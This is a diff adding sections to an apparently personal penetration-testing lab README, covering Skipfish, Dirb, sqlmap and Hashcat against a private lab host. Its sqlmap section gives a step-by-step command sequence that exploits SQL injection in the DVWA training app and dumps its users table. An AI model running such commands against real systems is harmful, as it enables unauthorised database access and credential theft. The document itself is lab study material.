@@ -106,6 +106,98 @@ It provides various features for assessing the security of web applications, inc
 
 ***
 
+## SKIPFISH
+
+Skipfish is a open-source Automated Penetration Testing tool.  
+
+Skipfish is used for information gathering and testing the security of websites and web servers. 
+
+Skipfish tool functions and makes a map on the console of the targeted site using recursive crawl and dictionary-based probes. 
+
+Skipfish tool gives us all the security checks that are active in the domain. 
+
+`skipfish -o SkipfishTEST http://192.168.232.11/`
+
+![Screenshot 2024-01-01 101228](https://github.com/gobi098/Cyber-Lab/assets/43345588/20a3c767-eb42-4e44-87da-608a16aff63e)
+
+![Screenshot 2024-01-01 101311](https://github.com/gobi098/Cyber-Lab/assets/43345588/a90381bb-6619-456d-ad84-2c4de2f0e494)
+
+
+***
+
+## Dirb
+
+Dirb is an online directory scanner that searches web servers for hidden files, directories, and pages.
+
+Dirb may be used to detect typical web server folders and files, such as admin pages, backup files, and configuration files. 
+
+It operates by sending [HTTP ]queries to the server and analyzing the answers to identify the existence of a file or directory.
+
+`dirb http://192.168.232.11/ -o result.txt`
+
+![Screenshot 2024-01-01 094453](https://github.com/gobi098/Cyber-Lab/assets/43345588/ed478cc4-bc56-4b6a-99cc-3afe2e39648a)
+
+![Screenshot 2024-01-01 094528](https://github.com/gobi098/Cyber-Lab/assets/43345588/1f0e7115-d517-4952-a60a-ce064d68a53f)
+
+***
+
+# Database Assessment
+
+## SQLMAP
+
+sqlmap is a powerful open-source penetration testing tool that automates the process of identifying and exploiting SQL injection vulnerabilities in web applications. 
+> SQL injection is a common and severe security vulnerability that occurs when an attacker is able to insert or manipulate SQL queries in a way that allows unauthorized access to the underlying database.
+
+`sqlmap -h`
+
+![Screenshot 2024-01-01 122113](https://github.com/gobi098/Cyber-Lab/assets/43345588/f7b2ffa5-77b0-44a0-93c9-acd6ef9f3cbf)
+
+`sqlmap -u "http://192.168.232.11/dvwa/vulnerabilities/sqli/?id=3&Submit=Submit#" --cookie="PHPSESSID=ac729f0d20984f5bfb92e6ccb58be7c4; security=low"`
+
+![Screenshot 2024-01-01 122146](https://github.com/gobi098/Cyber-Lab/assets/43345588/9a9b6198-c76b-4812-addc-6a4960234509)
+
+`sqlmap -u "http://192.168.232.11/dvwa/vulnerabilities/sqli/?id=3&Submit=Submit#" --cookie="PHPSESSID=ac729f0d20984f5bfb92e6ccb58be7c4; security=low" --dbs`
+
+![Screenshot 2024-01-01 122250](https://github.com/gobi098/Cyber-Lab/assets/43345588/deda18bc-f056-41e7-9ae5-759f734db625)
+
+`sqlmap -u "http://192.168.232.11/dvwa/vulnerabilities/sqli/?id=3&Submit=Submit#" --cookie="PHPSESSID=ac729f0d20984f5bfb92e6ccb58be7c4; security=low" -D dvwa --tables`
+
+![Screenshot 2024-01-01 123001](https://github.com/gobi098/Cyber-Lab/assets/43345588/fe52df4f-f1c9-4f19-8dab-cebe0ea2553e)
+
+`sqlmap -u "http://192.168.232.11/dvwa/vulnerabilities/sqli/?id=3&Submit=Submit#" --cookie="PHPSESSID=ac729f0d20984f5bfb92e6ccb58be7c4; security=low" -D dvwa -t users --columns`
+
+![Screenshot 2024-01-01 122418](https://github.com/gobi098/Cyber-Lab/assets/43345588/ab6b43ca-c46b-47db-a261-1452f5a1e632)
+
+`sqlmap -u "http://192.168.232.11/dvwa/vulnerabilities/sqli/?id=3&Submit=Submit#" --cookie="PHPSESSID=ac729f0d20984f5bfb92e6ccb58be7c4; security=low" -D dvwa -t users --dump`
+
+![Screenshot 2024-01-01 122341](https://github.com/gobi098/Cyber-Lab/assets/43345588/68daf1bb-5373-4ba3-9922-04945bf405a5)
+
+
+***
+
+# Password Attacks
+
+## Hashcat
+
+Hashcat is a open-source password recovery tool that uses brute-force and dictionary attacks to crack password hashes. 
+
+Hashcat supports a wide range of hashing algorithms and can utilize the computing power of GPUs for faster cracking. 
+
+Hashcat is often employed for security audits and penetration testing to assess the strength of passwords and identify potential vulnerabilities in systems. 
+
+Hashcat versatility and speed make it a valuable tool for cybersecurity professionals.
+
+![Screenshot 2024-01-01 123753](https://github.com/gobi098/Cyber-Lab/assets/43345588/a2eaf1ee-18fb-4c4a-871e-5b93de7f276e)
+
+![Screenshot 2024-01-01 125019](https://github.com/gobi098/Cyber-Lab/assets/43345588/ebae9eb6-554d-4705-ac90-cbc6ff238924)
+
+***
+
+## Hydra
+
+
+
+
 
 
 
